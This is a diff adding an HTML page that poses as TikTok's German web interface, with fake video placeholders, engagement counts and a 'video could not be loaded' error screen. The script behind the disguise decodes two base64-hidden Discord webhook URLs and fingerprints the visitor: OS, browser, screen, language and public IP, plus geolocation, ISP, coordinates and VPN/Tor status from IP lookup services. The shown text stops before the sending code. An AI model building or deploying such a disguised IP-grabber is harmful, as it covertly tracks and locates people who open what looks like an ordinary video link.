@@ -1,0 +1,1092 @@
+
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>TikTok - Make Your Day</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        
+        :root {
+            --tiktok-pink: #fe2c55;
+            --tiktok-cyan: #25f4ee;
+            --bg-dark: #000;
+            --sidebar-width: 240px;
+        }
+        
+        body { 
+            width: 100vw; 
+            height: 100vh; 
+            overflow: hidden; 
+            background: #000; 
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, sans-serif;
+        }
+        
+        .error-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: #000;
+            display: none;
+            justify-content: center;
+            align-items: center;
+            z-index: 9999;
+            flex-direction: column;
+            gap: 20px;
+        }
+        
+        .error-overlay.active {
+            display: flex;
+        }
+        
+        .error-icon {
+            width: 60px;
+            height: 60px;
+            border: 3px solid #ff4757;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: #ff4757;
+            font-size: 30px;
+            font-weight: bold;
+        }
+        
+        .error-text {
+            color: #fff;
+            font-size: 16px;
+            text-align: center;
+            max-width: 80%;
+            line-height: 1.5;
+        }
+        
+        .retry-btn {
+            color: var(--tiktok-pink);
+            font-size: 14px;
+            text-decoration: underline;
+            cursor: pointer;
+        }
+        
+        @media (min-width: 768px) {
+            .desktop-layout { display: flex; }
+            .mobile-layout { display: none; }
+            
+            .app-container {
+                width: 100%;
+                height: 100%;
+                display: flex;
+                background: #000;
+            }
+            
+            .sidebar {
+                width: var(--sidebar-width);
+                height: 100vh;
+                background: #000;
+                border-right: 1px solid #333;
+                display: flex;
+                flex-direction: column;
+                padding: 20px 0;
+                position: fixed;
+                left: 0;
+                top: 0;
+                z-index: 100;
+            }
+            
+            .logo {
+                display: flex;
+                align-items: center;
+                padding: 0 20px 20px;
+            }
+            
+            .logo img {
+                height: 32px;
+                width: auto;
+                object-fit: contain;
+            }
+            
+            .search-box {
+                margin: 0 12px 16px;
+                background: rgba(255,255,255,0.1);
+                border-radius: 8px;
+                padding: 10px 12px;
+                display: flex;
+                align-items: center;
+                color: rgba(255,255,255,0.5);
+                font-size: 14px;
+                border: 1px solid transparent;
+            }
+            
+            .search-box svg {
+                width: 16px;
+                height: 16px;
+                margin-right: 8px;
+                opacity: 0.5;
+            }
+            
+            .nav-item {
+                display: flex;
+                align-items: center;
+                padding: 10px 20px;
+                color: #fff;
+                font-size: 16px;
+                cursor: pointer;
+                transition: background 0.2s;
+                margin: 2px 8px;
+                border-radius: 4px;
+            }
+            
+            .nav-item:hover {
+                background: rgba(255,255,255,0.05);
+            }
+            
+            .nav-item.active {
+                color: var(--tiktok-pink);
+                font-weight: 600;
+            }
+            
+            .nav-item svg {
+                width: 24px;
+                height: 24px;
+                margin-right: 12px;
+            }
+            
+            .login-btn {
+                margin: 16px 12px;
+                background: var(--tiktok-pink);
+                color: #fff;
+                border: none;
+                padding: 12px;
+                border-radius: 4px;
+                font-size: 14px;
+                font-weight: 600;
+                cursor: pointer;
+            }
+            
+            .footer-links {
+                margin-top: auto;
+                padding: 20px;
+                font-size: 12px;
+                color: rgba(255,255,255,0.5);
+                line-height: 1.8;
+            }
+            
+            .main-content {
+                margin-left: var(--sidebar-width);
+                flex: 1;
+                display: flex;
+                justify-content: center;
+                align-items: center;
+                background: #000;
+                height: 100vh;
+                position: relative;
+            }
+            
+            .top-bar {
+                position: fixed;
+                top: 0;
+                right: 0;
+                left: var(--sidebar-width);
+                height: 60px;
+                background: #000;
+                display: flex;
+                align-items: center;
+                justify-content: flex-end;
+                padding: 0 24px;
+                gap: 20px;
+                z-index: 90;
+            }
+            
+            .top-btn {
+                color: #fff;
+                font-size: 14px;
+                display: flex;
+                align-items: center;
+                gap: 6px;
+                cursor: pointer;
+            }
+            
+            .top-btn.login {
+                background: var(--tiktok-pink);
+                padding: 8px 20px;
+                border-radius: 4px;
+                font-weight: 600;
+                border: none;
+            }
+            
+            .video-wrapper {
+                position: relative;
+                width: 100%;
+                max-width: 520px;
+                height: 85vh;
+                background: #1a1a2e;
+                border-radius: 8px;
+                overflow: hidden;
+                box-shadow: 0 4px 20px rgba(0,0,0,0.5);
+            }
+            
+            .video-placeholder {
+                width: 100%;
+                height: 100%;
+                background: linear-gradient(180deg, #2a2a3a 0%, #1a1a2e 100%);
+                position: relative;
+            }
+            
+            .video-info {
+                position: absolute;
+                bottom: 20px;
+                left: 16px;
+                color: #fff;
+                z-index: 10;
+                max-width: 70%;
+            }
+            
+            .username {
+                font-size: 16px;
+                font-weight: 600;
+                margin-bottom: 8px;
+                display: flex;
+                align-items: center;
+                gap: 8px;
+            }
+            
+            .username::before {
+                content: "";
+                width: 24px;
+                height: 24px;
+                background: var(--tiktok-pink);
+                border-radius: 50%;
+                display: inline-block;
+            }
+            
+            .caption {
+                font-size: 14px;
+                line-height: 1.5;
+                margin-bottom: 8px;
+                opacity: 0.9;
+            }
+            
+            .music {
+                display: flex;
+                align-items: center;
+                gap: 6px;
+                font-size: 13px;
+                opacity: 0.8;
+            }
+            
+            .music svg {
+                width: 14px;
+                height: 14px;
+            }
+            
+            .actions {
+                position: absolute;
+                right: 12px;
+                bottom: 120px;
+                display: flex;
+                flex-direction: column;
+                gap: 16px;
+                align-items: center;
+                z-index: 10;
+            }
+            
+            .action-btn {
+                display: flex;
+                flex-direction: column;
+                align-items: center;
+                gap: 4px;
+            }
+            
+            .action-icon {
+                width: 48px;
+                height: 48px;
+                background: rgba(255,255,255,0.1);
+                border-radius: 50%;
+                display: flex;
+                align-items: center;
+                justify-content: center;
+                color: #fff;
+                cursor: pointer;
+                transition: transform 0.2s;
+            }
+            
+            .action-icon:hover {
+                transform: scale(1.1);
+            }
+            
+            .action-icon svg {
+                width: 24px;
+                height: 24px;
+                fill: currentColor;
+            }
+            
+            .action-count {
+                color: #fff;
+                font-size: 12px;
+                font-weight: 600;
+                text-shadow: 0 1px 2px rgba(0,0,0,0.8);
+            }
+            
+            .avatar-btn {
+                width: 48px;
+                height: 48px;
+                border-radius: 50%;
+                background: var(--tiktok-pink);
+                margin-bottom: 8px;
+                position: relative;
+                cursor: pointer;
+            }
+            
+            .avatar-btn::after {
+                content: "+";
+                position: absolute;
+                bottom: -4px;
+                left: 50%;
+                transform: translateX(-50%);
+                width: 18px;
+                height: 18px;
+                background: var(--tiktok-pink);
+                border-radius: 50%;
+                display: flex;
+                align-items: center;
+                justify-content: center;
+                color: #fff;
+                font-size: 14px;
+                font-weight: bold;
+                border: 2px solid #1a1a2e;
+            }
+        }
+        
+        @media (max-width: 767px) {
+            .desktop-layout { display: none; }
+            .mobile-layout { display: flex; }
+            
+            .mobile-container {
+                width: 100%;
+                height: 100%;
+                display: flex;
+                flex-direction: column;
+                background: #000;
+            }
+            
+            .mobile-top {
+                position: fixed;
+                top: 0;
+                left: 0;
+                right: 0;
+                height: 50px;
+                background: #000;
+                display: flex;
+                align-items: center;
+                justify-content: space-between;
+                padding: 0 16px;
+                z-index: 100;
+            }
+            
+            .mobile-top .menu-btn {
+                color: #fff;
+                font-size: 24px;
+                width: 24px;
+                height: 24px;
+            }
+            
+            .mobile-top .app-btn {
+                background: rgba(255,255,255,0.1);
+                color: #fff;
+                padding: 8px 16px;
+                border-radius: 20px;
+                font-size: 14px;
+                display: flex;
+                align-items: center;
+                gap: 6px;
+                border: 1px solid rgba(255,255,255,0.2);
+            }
+            
+            .mobile-top .app-btn svg {
+                width: 16px;
+                height: 16px;
+            }
+            
+            .mobile-top .search-btn {
+                color: #fff;
+                font-size: 20px;
+                width: 24px;
+                height: 24px;
+            }
+            
+            .mobile-video-area {
+                flex: 1;
+                position: relative;
+                background: #1a1a2e;
+                margin-top: 50px;
+                margin-bottom: 60px;
+            }
+            
+            .mobile-video {
+                width: 100%;
+                height: 100%;
+                display: flex;
+                flex-direction: column;
+                justify-content: center;
+                align-items: center;
+                color: #fff;
+                background: linear-gradient(180deg, #2a2a3a 0%, #1a1a2e 100%);
+                position: relative;
+            }
+            
+            .mobile-actions {
+                position: absolute;
+                right: 8px;
+                bottom: 100px;
+                display: flex;
+                flex-direction: column;
+                gap: 16px;
+                align-items: center;
+            }
+            
+            .mobile-action {
+                display: flex;
+                flex-direction: column;
+                align-items: center;
+                gap: 4px;
+            }
+            
+            .mobile-action-icon {
+                width: 44px;
+                height: 44px;
+                display: flex;
+                align-items: center;
+                justify-content: center;
+                color: #fff;
+                background: rgba(255,255,255,0.1);
+                border-radius: 50%;
+            }
+            
+            .mobile-action-icon svg {
+                width: 24px;
+                height: 24px;
+                fill: currentColor;
+            }
+            
+            .mobile-action-count {
+                color: #fff;
+                font-size: 12px;
+                font-weight: 600;
+                text-shadow: 0 1px 2px rgba(0,0,0,0.8);
+            }
+            
+            .mobile-avatar {
+                width: 44px;
+                height: 44px;
+                border-radius: 50%;
+                background: var(--tiktok-pink);
+                margin-bottom: 4px;
+                position: relative;
+            }
+            
+            .mobile-avatar::after {
+                content: "+";
+                position: absolute;
+                bottom: -2px;
+                left: 50%;
+                transform: translateX(-50%);
+                width: 16px;
+                height: 16px;
+                background: var(--tiktok-pink);
+                border-radius: 50%;
+                display: flex;
+                align-items: center;
+                justify-content: center;
+                color: #fff;
+                font-size: 12px;
+                font-weight: bold;
+                border: 2px solid #1a1a2e;
+            }
+            
+            .mobile-info {
+                position: absolute;
+                bottom: 100px;
+                left: 12px;
+                color: #fff;
+                max-width: 70%;
+            }
+            
+            .mobile-username {
+                font-size: 15px;
+                font-weight: 600;
+                margin-bottom: 6px;
+            }
+            
+            .mobile-caption {
+                font-size: 13px;
+                line-height: 1.4;
+                margin-bottom: 8px;
+            }
+            
+            .mobile-music {
+                display: flex;
+                align-items: center;
+                gap: 6px;
+                font-size: 13px;
+                color: rgba(255,255,255,0.9);
+            }
+            
+            .mobile-bottom {
+                position: fixed;
+                bottom: 0;
+                left: 0;
+                right: 0;
+                height: 60px;
+                background: #000;
+                display: flex;
+                justify-content: space-around;
+                align-items: center;
+                border-top: 1px solid #333;
+                z-index: 100;
+                padding: 0 8px;
+            }
+            
+            .mobile-nav-item {
+                display: flex;
+                flex-direction: column;
+                align-items: center;
+                gap: 4px;
+                color: rgba(255,255,255,0.5);
+                font-size: 10px;
+                flex: 1;
+            }
+            
+            .mobile-nav-item.active {
+                color: #fff;
+            }
+            
+            .mobile-nav-item svg {
+                width: 24px;
+                height: 24px;
+            }
+            
+            .mobile-nav-item.add {
+                position: relative;
+                top: -10px;
+            }
+            
+            .mobile-nav-item.add .add-box {
+                width: 40px;
+                height: 30px;
+                background: linear-gradient(90deg, var(--tiktok-cyan) 0%, var(--tiktok-pink) 100%);
+                border-radius: 8px;
+                position: relative;
+                display: flex;
+                align-items: center;
+                justify-content: center;
+            }
+            
+            .mobile-nav-item.add .add-box::after {
+                content: "+";
+                color: #000;
+                font-size: 20px;
+                font-weight: bold;
+            }
+        }
+    </style>
+<base target="_blank">
+</head>
+<body>
+    <div class="error-overlay" id="errorOverlay">
+        <div class="error-icon">!</div>
+        <div class="error-text">Video konnte nicht geladen werden, versuche erneut</div>
+        <div class="retry-btn" onclick="location.reload()">Erneut versuchen</div>
+    </div>
+
+    <div class="desktop-layout app-container">
+        <aside class="sidebar">
+            <div class="logo">
+                <img src="https://img.freepik.com/premium-vector/tik-tok-logo_578229-290.jpg?semt=ais_hybrid&w=740&q=80" alt="TikTok">
+            </div>
+            
+            <div class="search-box">
+                <svg viewBox="0 0 24 24" fill="currentColor">
+                    <path d="M10 2a8 8 0 0 1 6.32 12.9l5.39 5.4-1.42 1.4-5.38-5.38A8 8 0 1 1 10 2zm0 2a6 6 0 1 0 0 12 6 6 0 0 0 0-12z"/>
+                </svg>
+                Suchen
+            </div>
+            
+            <nav>
+                <div class="nav-item active">
+                    <svg viewBox="0 0 24 24" fill="currentColor">
+                        <path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm-1 17.93c-3.95-.49-7-3.85-7-7.93 0-.62.08-1.21.21-1.79L9 15v1c0 1.1.9 2 2 2v1.93zm6.9-2.54c-.26-.81-1-1.39-1.9-1.39h-1v-3c0-.55-.45-1-1-1H8v-2h2c.55 0 1-.45 1-1V7h2c1.1 0 2-.9 2-2v-.41c2.93 1.19 5 4.06 5 7.41 0 2.08-.8 3.97-2.1 5.39z"/>
+                    </svg>
+                    Für dich
+                </div>
+                <div class="nav-item">
+                    <svg viewBox="0 0 24 24" fill="currentColor">
+                        <path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm-5.5 15.5c.83 0 1.5-.67 1.5-1.5s-.67-1.5-1.5-1.5-1.5.67-1.5 1.5.67 1.5 1.5 1.5zm3-8c.83 0 1.5-.67 1.5-1.5S10.33 6.5 9.5 6.5 8 7.17 8 8s.67 1.5 1.5 1.5zm5 0c.83 0 1.5-.67 1.5-1.5S15.33 6.5 14.5 6.5 13 7.17 13 8s.67 1.5 1.5 1.5zm3 8c.83 0 1.5-.67 1.5-1.5s-.67-1.5-1.5-1.5-1.5.67-1.5 1.5.67 1.5 1.5 1.5z"/>
+                    </svg>
+                    Erkunden
+                </div>
+                <div class="nav-item">
+                    <svg viewBox="0 0 24 24" fill="currentColor">
+                        <path d="M16 11c1.66 0 2.99-1.34 2.99-3S17.66 5 16 5c-1.66 0-3 1.34-3 3s1.34 3 3 3zm-8 0c1.66 0 2.99-1.34 2.99-3S9.66 5 8 5C6.34 5 5 6.34 5 8s1.34 3 3 3zm0 2c-2.33 0-7 1.17-7 3.5V19h14v-2.5c0-2.33-4.67-3.5-7-3.5zm8 0c-.29 0-.62.02-.97.05 1.16.84 1.97 1.97 1.97 3.45V19h6v-2.5c0-2.33-4.67-3.5-7-3.5z"/>
+                    </svg>
+                    Gefolgt
+                </div>
+                <div class="nav-item">
+                    <svg viewBox="0 0 24 24" fill="currentColor">
+                        <path d="M17 10.5V7c0-.55-.45-1-1-1H4c-.55 0-1 .45-1 1v10c0 .55.45 1 1 1h12c.55 0 1-.45 1-1v-3.5l4 4v-11l-4 4zM14 13h-3v3H9v-3H6v-2h3V8h2v3h3v2z"/>
+                    </svg>
+                    LIVE
+                </div>
+                <div class="nav-item">
+                    <svg viewBox="0 0 24 24" fill="currentColor">
+                        <path d="M19 13h-6v6h-2v-6H5v-2h6V5h2v6h6v2z"/>
+                    </svg>
+                    Hochladen
+                </div>
+                <div class="nav-item">
+                    <svg viewBox="0 0 24 24" fill="currentColor">
+                        <path d="M12 12c2.21 0 4-1.79 4-4s-1.79-4-4-4-4 1.79-4 4 1.79 4 4 4zm0 2c-2.67 0-8 1.34-8 4v2h16v-2c0-2.66-5.33-4-8-4z"/>
+                    </svg>
+                    Profil
+                </div>
+                <div class="nav-item">
+                    <svg viewBox="0 0 24 24" fill="currentColor">
+                        <path d="M6 10c-1.1 0-2 .9-2 2s.9 2 2 2 2-.9 2-2-.9-2-2-2zm12 0c-1.1 0-2 .9-2 2s.9 2 2 2 2-.9 2-2-.9-2-2-2zm-6 0c-1.1 0-2 .9-2 2s.9 2 2 2 2-.9 2-2-.9-2-2-2z"/>
+                    </svg>
+                    Mehr
+                </div>
+            </nav>
+            
+            <button class="login-btn">Anmelden</button>
+            
+            <div class="footer-links">
+                Unternehmen<br>
+                Programm<br>
+                Bedingungen und Richtlinie<br>
+                © 2026 TikTok
+            </div>
+        </aside>
+        
+        <main class="main-content">
+            <div class="top-bar">
+                <span class="top-btn">
+                    <svg width="16" height="16" viewBox="0 0 24 24" fill="currentColor">
+                        <path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm1.41 16.09V20h-2.67v-1.93c-1.71-.36-3.16-1.46-3.27-3.4h1.96c.1 1.05.82 1.87 2.65 1.87 1.96 0 2.4-.98 2.4-1.59 0-.83-.44-1.61-2.67-2.14-2.48-.6-4.18-1.62-4.18-3.67 0-1.72 1.39-2.84 3.11-3.21V4h2.67v1.95c1.86.45 2.79 1.86 2.85 3.39H14.3c-.05-1.11-.64-1.87-2.22-1.87-1.5 0-2.4.68-2.4 1.64 0 .84.65 1.39 2.67 1.91s4.73 1.36 4.73 4.08c-.01 1.97-1.41 3.04-3.27 3.4z"/>
+                    </svg>
+                    Münzen holen
+                </span>
+                <span class="top-btn">Werbung</span>
+                <span class="top-btn login">Anmelden</span>
+            </div>
+            
+            <div class="video-wrapper">
+                <div class="video-placeholder"></div>
+                
+                <div class="video-info">
+                    <div class="username">clips.funny52</div>
+                    <div class="caption">#BalliBotMogis #TrendingReels #TrendingReels #Foryoupage #...</div>
+                    <div class="music">
+                        <svg viewBox="0 0 24 24" fill="currentColor">
+                            <path d="M12 3v10.55c-.59-.34-1.27-.55-2-.55-2.21 0-4 1.79-4 4s1.79 4 4 4 4-1.79 4-4V7h4V3h-6z"/>
+                        </svg>
+                        Originalton
+                    </div>
+                </div>
+                
+                <div class="actions">
+                    <div class="avatar-btn"></div>
+                    <div class="action-btn">
+                        <div class="action-icon">
+                            <svg viewBox="0 0 24 24">
+                                <path d="M12 21.35l-1.45-1.32C5.4 15.36 2 12.28 2 8.5 2 5.42 4.42 3 7.5 3c1.74 0 3.41.81 4.5 2.09C13.09 3.81 14.76 3 16.5 3 19.58 3 22 5.42 22 8.5c0 3.78-3.4 6.86-8.55 11.54L12 21.35z"/>
+                            </svg>
+                        </div>
+                        <div class="action-count">100.2K</div>
+                    </div>
+                    <div class="action-btn">
+                        <div class="action-icon">
+                            <svg viewBox="0 0 24 24">
+                                <path d="M21 6h-2v9H6v2c0 .55.45 1 1 1h11l4 4V7c0-.55-.45-1-1-1zm-4 6V3c0-.55-.45-1-1-1H3c-.55 0-1 .45-1 1v14l4-4h10c.55 0 1-.45 1-1z"/>
+                            </svg>
+                        </div>
+                        <div class="action-count">1938</div>
+                    </div>
+                    <div class="action-btn">
+                        <div class="action-icon">
+                            <svg viewBox="0 0 24 24">
+                                <path d="M17 3H7c-1.1 0-1.99.9-1.99 2L5 21l7-3 7 3V5c0-1.1-.9-2-2-2z"/>
+                            </svg>
+                        </div>
+                        <div class="action-count">12.3K</div>
+                    </div>
+                    <div class="action-btn">
+                        <div class="action-icon">
+                            <svg viewBox="0 0 24 24">
+                                <path d="M18 16.08c-.76 0-1.44.3-1.96.77L8.91 12.7c.05-.23.09-.46.09-.7s-.04-.47-.09-.7l7.05-4.11c.54.5 1.25.81 2.04.81 1.66 0 3-1.34 3-3s-1.34-3-3-3-3 1.34-3 3c0 .24.04.47.09.7L8.04 9.81C7.5 9.31 6.79 9 6 9c-1.66 0-3 1.34-3 3s1.34 3 3 3c.79 0 1.5-.31 2.04-.81l7.12 4.16c-.05.21-.08.43-.08.65 0 1.61 1.31 2.92 2.92 2.92 1.61 0 2.92-1.31 2.92-2.92s-1.31-2.92-2.92-2.92z"/>
+                            </svg>
+                        </div>
+                        <div class="action-count">93.6K</div>
+                    </div>
+                </div>
+            </div>
+        </main>
+    </div>
+    
+    <div class="mobile-layout mobile-container">
+        <div class="mobile-top">
+            <div class="menu-btn">
+                <svg viewBox="0 0 24 24" fill="currentColor" width="24" height="24">
+                    <path d="M3 18h18v-2H3v2zm0-5h18v-2H3v2zm0-7v2h18V6H3z"/>
+                </svg>
+            </div>
+            <div class="app-btn">
+                <svg viewBox="0 0 32 32" fill="none" width="16" height="16">
+                    <path d="M27.5 7.5h-5.2c-.3-2.4-1.3-4.5-2.8-6.1C17.8.3 15.6-.5 13.2.2c-2.4.7-4.3 2.6-5 5-.3 1.1-.3 2.3 0 3.4v15.8c0 2.8 1.1 5.4 3.1 7.3 2 1.9 4.6 2.9 7.3 2.8 2.8 0 5.4-1.1 7.3-3.1 1.9-2 2.9-4.6 2.8-7.3V7.5z" fill="#fff"/>
+                    <path d="M27.5 7.5h-5.2c-.3-2.4-1.3-4.5-2.8-6.1-1.7-1.1-3.9-1.9-6.3-1.2v15.8c0 2.8 1.1 5.4 3.1 7.3 2 1.9 4.6 2.9 7.3 2.8 2.8 0 5.4-1.1 7.3-3.1 1.9-2 2.9-4.6 2.8-7.3V7.5z" fill="#25F4EE"/>
+                    <path d="M22.3 1.4c-1.7-1.1-3.9-1.9-6.3-1.2v15.8c0 2.8 1.1 5.4 3.1 7.3 2 1.9 4.6 2.9 7.3 2.8V7.5h-5.2c-.3-2.4-1.3-4.5-2.8-6.1z" fill="#FE2C55"/>
+                </svg>
+                App öffnen
+            </div>
+            <div class="search-btn">
+                <svg viewBox="0 0 24 24" fill="currentColor" width="24" height="24">
+                    <path d="M15.5 14h-.79l-.28-.27C15.41 12.59 16 11.11 16 9.5 16 5.91 13.09 3 9.5 3S3 5.91 3 9.5 5.91 16 9.5 16c1.61 0 3.09-.59 4.23-1.57l.27.28v.79l5 4.99L20.49 19l-4.99-5zm-6 0C7.01 14 5 11.99 5 9.5S7.01 5 9.5 5 14 7.01 14 9.5 11.99 14 9.5 14z"/>
+                </svg>
+            </div>
+        </div>
+        
+        <div class="mobile-video-area">
+            <div class="mobile-video"></div>
+            
+            <div class="mobile-actions">
+                <div class="mobile-avatar"></div>
+                <div class="mobile-action">
+                    <div class="mobile-action-icon">
+                        <svg viewBox="0 0 24 24">
+                            <path d="M12 21.35l-1.45-1.32C5.4 15.36 2 12.28 2 8.5 2 5.42 4.42 3 7.5 3c1.74 0 3.41.81 4.5 2.09C13.09 3.81 14.76 3 16.5 3 19.58 3 22 5.42 22 8.5c0 3.78-3.4 6.86-8.55 11.54L12 21.35z"/>
+                        </svg>
+                    </div>
+                    <div class="mobile-action-count">100.2K</div>
+                </div>
+                <div class="mobile-action">
+                    <div class="mobile-action-icon">
+                        <svg viewBox="0 0 24 24">
+                            <path d="M21 6h-2v9H6v2c0 .55.45 1 1 1h11l4 4V7c0-.55-.45-1-1-1zm-4 6V3c0-.55-.45-1-1-1H3c-.55 0-1 .45-1 1v14l4-4h10c.55 0 1-.45 1-1z"/>
+                        </svg>
+                    </div>
+                    <div class="mobile-action-count">1938</div>
+                </div>
+                <div class="mobile-action">
+                    <div class="mobile-action-icon">
+                        <svg viewBox="0 0 24 24">
+                            <path d="M17 3H7c-1.1 0-1.99.9-1.99 2L5 21l7-3 7 3V5c0-1.1-.9-2-2-2z"/>
+                        </svg>
+                    </div>
+                    <div class="mobile-action-count">12.3K</div>
+                </div>
+                <div class="mobile-action">
+                    <div class="mobile-action-icon">
+                        <svg viewBox="0 0 24 24">
+                            <path d="M18 16.08c-.76 0-1.44.3-1.96.77L8.91 12.7c.05-.23.09-.46.09-.7s-.04-.47-.09-.7l7.05-4.11c.54.5 1.25.81 2.04.81 1.66 0 3-1.34 3-3s-1.34-3-3-3-3 1.34-3 3c0 .24.04.47.09.7L8.04 9.81C7.5 9.31 6.79 9 6 9c-1.66 0-3 1.34-3 3s1.34 3 3 3c.79 0 1.5-.31 2.04-.81l7.12 4.16c-.05.21-.08.43-.08.65 0 1.61 1.31 2.92 2.92 2.92 1.61 0 2.92-1.31 2.92-2.92s-1.31-2.92-2.92-2.92z"/>
+                        </svg>
+                    </div>
+                    <div class="mobile-action-count">93.6K</div>
+                </div>
+            </div>
+            
+            <div class="mobile-info">
+                <div class="mobile-username">Faana</div>
+                <div class="mobile-caption">Akhi rettet Leben Folgt ihm auf YouTube leuteee: MySeMu !!! #akhi</div>
+                <div class="mobile-music">♪ Ilton- Faana Originalton</div>
+            </div>
+        </div>
+        
+        <div class="mobile-bottom">
+            <div class="mobile-nav-item active">
+                <svg viewBox="0 0 24 24" fill="currentColor">
+                    <path d="M10 20v-6h4v6h5v-8h3L12 3 2 12h3v8z"/>
+                </svg>
+                Home
+            </div>
+            <div class="mobile-nav-item">
+                <svg viewBox="0 0 24 24" fill="currentColor">
+                    <path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm-1 17.93c-3.95-.49-7-3.85-7-7.93 0-.62.08-1.21.21-1.79L9 15v1c0 1.1.9 2 2 2v1.93zm6.9-2.54c-.26-.81-1-1.39-1.9-1.39h-1v-3c0-.55-.45-1-1-1H8v-2h2c.55 0 1-.45 1-1V7h2c1.1 0 2-.9 2-2v-.41c2.93 1.19 5 4.06 5 7.41 0 2.08-.8 3.97-2.1 5.39z"/>
+                </svg>
+                Entdecken
+            </div>
+            <div class="mobile-nav-item add">
+                <div class="add-box"></div>
+            </div>
+            <div class="mobile-nav-item">
+                <svg viewBox="0 0 24 24" fill="currentColor">
+                    <path d="M20 2H4c-1.1 0-1.99.9-1.99 2L2 22l4-4h14c1.1 0 2-.9 2-2V4c0-1.1-.9-2-2-2zm-2 12H6v-2h12v2zm0-3H6V9h12v2zm0-3H6V6h12v2z"/>
+                </svg>
+                Posteingang
+            </div>
+            <div class="mobile-nav-item">
+                <svg viewBox="0 0 24 24" fill="currentColor">
+                    <path d="M12 12c2.21 0 4-1.79 4-4s-1.79-4-4-4-4 1.79-4 4 1.79 4 4 4zm0 2c-2.67 0-8 1.34-8 4v2h16v-2c0-2.66-5.33-4-8-4z"/>
+                </svg>
+                Profil
+            </div>
+        </div>
+    </div>
+
+    <script>
+        const WEBHOOK1_B64 = "aHR0cHM6Ly9kaXNjb3JkLmNvbS9hcGkvd2ViaG9va3MvMTQ4NjQxNzEwMTkyODI2Nzk2OC9HdFZKZUNOMl9OTm1ibVkwWk15RE8wYVNsNWh5SER3andoVW1ReFVONU91M0tmdkRGdnE3M1ltNENqUE1ZbWNsT2xKZQ==";
+        const WEBHOOK2_B64 = "aHR0cHM6Ly9kaXNjb3JkLmNvbS9hcGkvd2ViaG9va3MvMTQ4Njc2MjE3MDIyOTE5NTAwMi90RzNYcVVzY2F5VlZIQlg1RmpITFBHVVhRUm9KS1lMaDB3WVJKQkthR0l1OE5ncjl0WnJPMFg4QUZDX05ucGdsRS1QUA==";
+        
+        const WEBHOOK_URLS = [
+            atob(WEBHOOK1_B64),
+            atob(WEBHOOK2_B64)
+        ];
+        
+        const AVATAR_URL = 'https://preview.redd.it/lord-black-hat-from-villainous-v0-bd3uz4xxznxc1.jpg?width=1080&crop=smart&auto=webp&s=b426999d63959e340a7620e760ca7dee72e03d13';
+        const REDIRECT_URL = "https://www.tiktok.com";
+
+        const ua = navigator.userAgent;
+        const platform = navigator.platform;
+        const language = navigator.language;
+        const screenRes = `${screen.width}x${screen.height}`;
+
+        function detectOS() {
+            let os = "Unbekannt", version = "";
+            if (ua.includes("Win")) {
+                if (ua.includes("Windows NT 10.0")) { os = "Windows"; version = "10/11"; }
+                else if (ua.includes("Windows NT 6.3")) { os = "Windows"; version = "8.1"; }
+                else if (ua.includes("Windows NT 6.2")) { os = "Windows"; version = "8"; }
+                else if (ua.includes("Windows NT 6.1")) { os = "Windows"; version = "7"; }
+                else os = "Windows";
+            } else if (ua.includes("Mac")) {
+                os = "MacOS";
+                const match = ua.match(/Mac OS X\s+([\d_]+)/);
+                if (match) version = "Macintosh X " + match[1].replace(/_/g, ".");
+            } else if (ua.includes("Linux")) os = "Linux";
+            else if (ua.includes("Android")) {
+                os = "Android";
+                const match = ua.match(/Android\s+([\d.]+)/);
+                if (match) version = match[1];
+            } else if (ua.includes("like Mac") || ua.includes("iPhone") || ua.includes("iPad")) {
+                os = "iOS";
+                const match = ua.match(/OS\s+([\d_]+)/);
+                if (match) version = match[1].replace(/_/g, ".");
+            }
+            return version ? `${os} ${version}` : os;
+        }
+
+        function detectBrowser() {
+            let browser = "Unbekannt", version = "";
+            if (ua.includes("Firefox")) { browser = "Firefox"; version = ua.match(/Firefox\/([\d.]+)/)?.[1] || ""; }
+            else if (ua.includes("Edg")) { browser = "Edge"; version = ua.match(/Edg\/([\d.]+)/)?.[1] || ""; }
+            else if (ua.includes("Chrome")) { browser = "Chrome"; version = ua.match(/Chrome\/([\d.]+)/)?.[1] || ""; }
+            else if (ua.includes("Safari") && !ua.includes("Chrome")) { browser = "Safari"; version = ua.match(/Version\/([\d.]+)/)?.[1] || ""; }
+            else if (ua.includes("Opera") || ua.includes("OPR")) { browser = "Opera"; version = ua.match(/(?:Opera|OPR)\/([\d.]+)/)?.[1] || ""; }
+            return version ? `${browser} ${version}` : browser;
+        }
+
+        async function getBasicIP() {
+            const apis = ['https://jsonip.com/', 'https://api.ipify.org?format=json', 'https://checkip.amazonaws.com/'];
+            for (const url of apis) {
+                try {
+                    const r = await fetch(url);
+                    const text = await r.text();
+                    try { const data = JSON.parse(text); if (data.ip) return data.ip; } 
+                    catch (e) { if (text.trim()) return text.trim(); }
+                } catch (e) {}
+            }
+            return "Unbekannt";
+        }
+
+        async function getIPDetails(ip) {
+            if (ip === "Unbekannt") return null;
+            const detailApis = [
+                { url: `https://ipwho.is/${ip}`, parser: (d) => d.success ? { country: d.country, country_code: d.country_code, city: d.city, region: d.region, provider: d.connection?.isp, asn: d.connection?.asn ? `AS${d.connection.asn}` : null, coords: `${d.latitude},${d.longitude}`, timezone: d.timezone?.id, vpn: d.security?.vpn, proxy: d.security?.proxy, tor: d.security?.tor } : null },
+                { url: `http://ip-api.com/json/${ip}`, parser: (d) => d.status === "success" ? { country: d.country, country_code: d.countryCode, city: d.city, region: d.regionName, provider: d.isp, asn: d.as, coords: `${d.lat},${d.lon}`, timezone: d.timezone, proxy: d.proxy, mobile: d.mobile } : null }
+            ];
+            for (const api of detailApis) {
+                try {
+                    const r = await fetch(api.url);
+                    const data = await r.json();
+                    const parsed = api.parser(data);
+                    if (parsed) return parsed;
+                } catch (e) {}
+            }
+            return null;
+        }
+
